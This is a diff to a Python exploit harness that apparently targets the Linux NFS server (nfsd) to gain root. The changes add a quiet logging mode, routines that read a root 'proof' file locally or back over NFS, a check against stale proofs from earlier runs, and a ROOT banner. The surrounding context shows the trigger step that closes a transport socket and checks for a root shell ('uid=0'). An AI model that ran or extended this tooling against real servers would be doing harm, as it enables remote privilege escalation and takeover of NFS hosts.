@@ -145,6 +145,9 @@ SHELL_INTERACTIVE = os.environ.get("TF_SHELL_INTERACTIVE", "0") in (
 # a completely fresh chain: no trigger was sent, so the server state is still
 # intact and a second lottery ticket is worth more than aborting.
 RETRIES = max(1, int(os.environ.get("TF_RETRIES", "1")))
+# TF_QUIET=1 keeps the progress lines but drops the per-mark/per-record flood
+# ([J]/[D]/[P0]/[P1]/[V]/[F]); the JSONL ledger is still written in full.
+QUIET = os.environ.get("TF_QUIET", "0") in ("1", "yes", "true")
 # A trigger that produced no proof is normally fatal (the callback ran with a
 # bad sub_info and oopsed).  If the target still answers, a fresh chain can be
 # tried: the wedged transport is one xprt, nfsd's other threads keep serving.
@@ -224,7 +227,12 @@ import tf_callback_model as M                             # noqa: E402
 
 
 # ------------------------------------------------------------------ logging
+_QUIET_DROP = ("[J] ", "[D] ", "[P0] ", "[P1] ", "[V] ", "[F] ")
+
+
 def log(msg=""):
+    if QUIET and any(m in msg for m in _QUIET_DROP):
+        return
     print("%7.2fs %s" % (time.time() - T0, msg), flush=True)
 
 
@@ -239,6 +247,42 @@ def rec(kind, **kw):
 
 def hx(v):
     return None if v is None else "%#x" % v
+
+
+def _proof_local():
+    """Proof as seen by an attacker that runs on the NFS server."""
+    try:
+        if os.path.exists(PROOF):
+            with open(PROOF) as fh:
+                return fh.read().strip() or None
+    except OSError:
+        pass
+    return None
+
+
+_PROOF_ERR = [None]
+
+
+def _proof_remote():
+    """Proof read back over NFS: it lives on the server, not on the attacker
+    when the attacker is remote (e.g. host-side run behind a port-forward).
+    A missing file is normal while the helper has not run yet; only report a
+    distinct error once."""
+    try:
+        import nfs2root_final as F
+        raw = F.read_file(HOST, PORT, PROOF)
+        return raw.decode("utf-8", "replace").strip() or None
+    except Exception as exc:                                # noqa: BLE001
+        err = repr(exc)
+        if not QUIET and err != _PROOF_ERR[0]:
+            log("[proof] remote read: %s" % err)
+            _PROOF_ERR[0] = err
+        return None
+
+
+def _proof_any():
+    txt = _proof_local()
+    return txt if txt else _proof_remote()
 
 
 # --------------------------------------------------------------- instrument
@@ -1688,6 +1732,11 @@ def stage(name, ok, **kw):
     """One (stage, ok) row per end-game step: the per-stage success rate."""
     STAGES.append(dict(stage=name, ok=bool(ok)))
     rec("stage", name=name, ok=bool(ok), **kw)
+    if QUIET:
+        extra = ""
+        if name == "slide" and kw.get("slide"):
+            extra = " (%s)" % kw["slide"]
+        log("[stage] %-24s %s%s" % (name, "ok" if ok else "FAIL", extra))
     return ok
 
 
@@ -2377,28 +2426,41 @@ def run_endgame(ch, args):
     log("[T] closing socket X (XPT_CLOSE -> svc_delete_xprt -> call_xpt_users)")
     global TRIGGERED
     TRIGGERED = True
+    # A stale proof from an earlier run must not be mistaken for success; the
+    # helper appends a fresh UUID, so the content changes on every execution.
+    baseline = _proof_any()
     X.close()
     t_trig = time.time()
-    proof = None
-    for _ in range(60):
+    proof, proof_src = None, None
+    deadline = time.time() + 10.0
+    i = 0
+    while time.time() < deadline:
         time.sleep(0.1)
-        if os.path.exists(PROOF):
-            try:
-                with open(PROOF) as fh:
-                    txt = fh.read().strip()
-            except OSError:
-                continue
-            if txt:
-                proof = txt
-                break
+        txt = _proof_local()
+        src = "local"
+        if not txt and i % 5 == 0:
+            txt = _proof_remote()
+            src = "nfs"
+        i += 1
+        if txt and txt != baseline:
+            proof, proof_src = txt, src
+            break
     sh_text = shell_take(ls) if ls is not None else None
     rec("trigger", closed=True, latency=round(time.time() - t_trig, 3),
-        proof=proof, shell=bool(sh_text))
+        proof=proof, proof_src=proof_src, shell=bool(sh_text))
     stage("trigger", bool(proof))
     [s.close() for s in NM]
     GX.close()
     if proof:
-        log("[ROOT] proof:\n%s" % proof)
+        first = proof.splitlines()[0] if proof else ""
+        log("")
+        log("=" * 62)
+        log("  ROOT  id: %s" % first)
+        log("  proof read via %s" % proof_src)
+        log("=" * 62)
+        log(proof)
+    else:
+        log("[!] trigger sent, no proof appeared (local or NFS read)")
     if ls is not None:
         ok = bool(proof) and bool(sh_text) and "uid=0" in sh_text
         log("[SH] shell mode: %s" % ("ROOT SHELL OK" if ok else "FAILED"))
